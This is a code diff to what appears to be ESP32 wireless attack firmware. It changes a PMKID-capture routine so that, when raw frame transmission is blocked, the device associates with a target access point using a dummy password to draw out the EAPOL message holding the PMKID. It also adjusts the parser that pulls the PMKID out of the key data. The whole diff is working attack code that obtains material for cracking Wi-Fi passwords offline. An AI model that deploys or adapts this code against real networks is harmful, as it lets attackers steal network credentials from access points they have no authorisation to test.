@@ -297,7 +297,21 @@ esp_err_t pmkid_probe(const uint8_t *bssid, uint8_t ch) {
   *p++ = 0x00;
   for (int i = 0; i < 16; i++)
     *p++ = 0xFF;
-  esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+  esp_err_t tx_err =
+      esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+  if (tx_err != ESP_OK) {
+    /* ESP-IDF v6.1 blocks raw 0xB0/0x00 TX; use real STA association with a
+       dummy PSK so the target AP transmits EAPOL M1 containing the PMKID. */
+    wifi_config_t sc = {0};
+    memcpy(sc.sta.ssid, s_ssid, s_ssid_len);
+    memcpy(sc.sta.bssid, bssid, 6);
+    sc.sta.bssid_set = true;
+    sc.sta.channel = ch;
+    strcpy((char *)sc.sta.password, "00000000");
+    esp_wifi_disconnect();
+    esp_wifi_set_config(WIFI_IF_STA, &sc);
+    esp_wifi_connect();
+  }
 
   sc_out("I,%lu,pmkid_probe,%02x:%02x:%02x:%02x:%02x:%02x,%u\n",
          (unsigned long)now_ms(), sta[0], sta[1], sta[2], sta[3], sta[4],
@@ -307,12 +321,12 @@ esp_err_t pmkid_probe(const uint8_t *bssid, uint8_t ch) {
 
 void pmkid_extract(const uint8_t *bssid, const uint8_t *sta, const uint8_t *eap,
                    uint16_t len) {
-  if (len < 20)
+  if (len < 99)
     return;
-  uint16_t kd = ((uint16_t)eap[11] << 8) | eap[12];
-  if (!kd || 13 + kd > len)
+  uint16_t kd = ((uint16_t)eap[97] << 8) | eap[98];
+  if (!kd || 99 + kd > len)
     return;
-  const uint8_t *p = eap + 13, *end = p + kd;
+  const uint8_t *p = eap + 99, *end = p + kd;
 
   while (p + 6 <= end) {
     if (p[0] == 0xDD && p[1] == 0x14 && p[2] == 0x00 && p[3] == 0x0F &&
